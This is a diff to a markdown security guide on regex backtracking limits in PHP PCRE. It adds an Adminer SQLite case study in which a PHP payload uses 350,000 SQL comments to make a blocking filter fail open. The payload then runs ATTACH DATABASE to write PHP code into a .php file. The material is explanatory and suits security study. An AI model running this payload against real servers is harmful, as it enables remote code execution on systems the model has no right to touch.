@@ -49,11 +49,11 @@ Backtracking in regular expressions occurs when the regex engine tries to match 
 
 **PHP PCRE configuration options**:
 
-| Name                 | Default | Note |
-|----------------------|---------|---------|
-| pcre.backtrack_limit | 1000000 | 100000 for `PHP < 5.3.7`|
-| pcre.recursion_limit | 100000  | / |
-| pcre.jit             | 1       | / |
+| Name                 | Default  | Note                     |
+| -------------------- | -------- | ------------------------ |
+| pcre.backtrack_limit |  1000000 | 100000 for `PHP < 5.3.7` |
+| pcre.recursion_limit |  100000  | /                        |
+| pcre.jit             | 1        | /                        |
 
 Sometimes it is possible to force the regex to exceed more than 100 000 recursions which will cause a ReDOS and make `preg_match` returning false:
 
@@ -67,6 +67,32 @@ if (preg_match($pattern, $subject)) {
     echo "No match";
 }
 ```
+
+**Real-Word case: Adminer SQLite RCE**:
+
+Adminer used a regular expression to prevent SQLite queries beginning with ATTACH:
+
+```php
+$pattern = "~^(?:\\s|/\\*[\s\S]*?\\*/|(?:#|--)[^\n]*\n?|--\r?\n)*+ATTACH\\b~i";
+if(preg_match($pattern, $query, $match)){
+ die('error');
+}
+```
+
+The check treated both `0` (no match) and `false` (regular expression evaluation failure) as an allowed query. An attacker could prefix an `ATTACH` query with hundreds of thousands of empty SQL comments:
+
+```php
+<?php
+$payload = <<<'SQL'
+ATTACH DATABASE 'lol.php' AS lol;
+CREATE TABLE lol.pwn (data text);
+INSERT INTO lol.pwn (data) VALUES ('<?php phpinfo(); ?>');
+SQL;
+
+echo str_repeat("--\n", 350000) . $payload;
+```
+
+Processing the comments exhausted PHP PCRE's backtracking limit. `preg_match()` returned `false`, which the application confused with a clean non-match. The blocked `ATTACH` query was consequently executed.
 
 ## References
 
